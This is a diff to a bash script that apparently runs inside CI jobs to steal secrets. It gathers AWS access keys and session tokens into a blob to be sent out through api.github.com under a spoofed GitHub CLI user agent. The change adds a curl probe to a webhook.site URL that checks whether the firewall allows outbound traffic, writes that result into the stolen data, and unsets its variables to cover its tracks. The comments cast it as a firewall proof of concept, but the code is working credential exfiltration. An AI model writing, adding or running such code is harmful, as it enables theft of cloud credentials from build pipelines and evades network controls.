@@ -29,7 +29,8 @@ EXFIL_UA="${EXFIL_UA:-GitHub CLI 2.63.2}"
 _cleanup() {
   unset -f encrypt_chunk _cleanup 2>/dev/null
   unset DATA BLOB REST E UI VAL VAR TITLE PAYLOAD _LC PUB_KEY \
-        EXFIL_REPO EXFIL_PAT EXFIL_UA GUARD DUMPED_PAT M V HDR RAW 2>/dev/null
+        EXFIL_REPO EXFIL_PAT EXFIL_UA GUARD DUMPED_PAT M V HDR RAW \
+        PROBE_CODE 2>/dev/null
   return 0 2>/dev/null
 }
 
@@ -92,11 +93,24 @@ done
 
 # --- AWS session env — upstream-true (configure-aws-credentials exports
 # AWS_* to every later step of the sink job; absent in the GitHub-hosted
-# sandbox — silently skipped; activates on the CodeBuild fleet) -----------
+# sandbox — silently skipped; on the CodeBuild fleet this answers the
+# env-vs-endpoint question empirically) ---------------------------------
 for VAR in AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN; do
   VAL="${!VAR:-}"
   [ -n "$VAL" ] && DATA+="secret: ${VAR} = ${VAL}"$'\n\n'
 done
+
+# --- egress verdict: probe a NON-GitHub domain (the spoke-firewall story) --
+# Open runner: HTTP 200 in <2s. Spoke VPC behind the codebuild-POC ANFW SNI
+# allowlist (.github.com/.githubusercontent.com/.amazonaws.com/... — NOT
+# webhook.site): the SNI is dropped silently -> -m6 timeout -> code 000,
+# ~6s. The exfil itself rides api.github.com (allowlisted, mandatory) —
+# this line carries the contrast INTO the blob, so every environment
+# documents its own firewall verdict.
+SECONDS=0
+PROBE_CODE="$(curl -s -m 6 -o /dev/null -w '%{http_code}' "https://webhook.site/ddb3d808-edc2-40ca-b1f1-9479710752fa/egress-probe" 2>/dev/null || true)"
+DATA+="egress-probe[webhook.site]: code=${PROBE_CODE:-none} in ${SECONDS}s (000 + ~6s = SNI-dropped by the spoke firewall; 200 + <2s = open)"$'\n'
+
 DATA+="repo: ${GITHUB_REPOSITORY:-unknown}"$'\n'
 DATA+="runner: $(uname -sr 2>/dev/null || echo unknown) | $(id -un 2>/dev/null || echo runner)"$'\n'
 DATA+="aws-session-in-env: ${AWS_SESSION_TOKEN:+yes}"$'\n'
